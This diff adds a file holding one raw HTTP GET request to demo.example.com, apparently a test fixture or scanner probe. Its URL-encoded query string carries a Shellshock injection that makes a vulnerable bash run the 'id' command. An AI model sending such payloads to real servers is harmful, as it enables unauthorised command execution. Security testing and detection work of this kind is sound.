@@ -1,0 +1,4 @@
+GET /a?q=%28%29%2B%7B%2B%3A%3B%7D%3B%2B%2Fbin%2Fbash%2B-c%2B%22id%22 HTTP/1.1
+Host: demo.example.com
+Connection: close
+
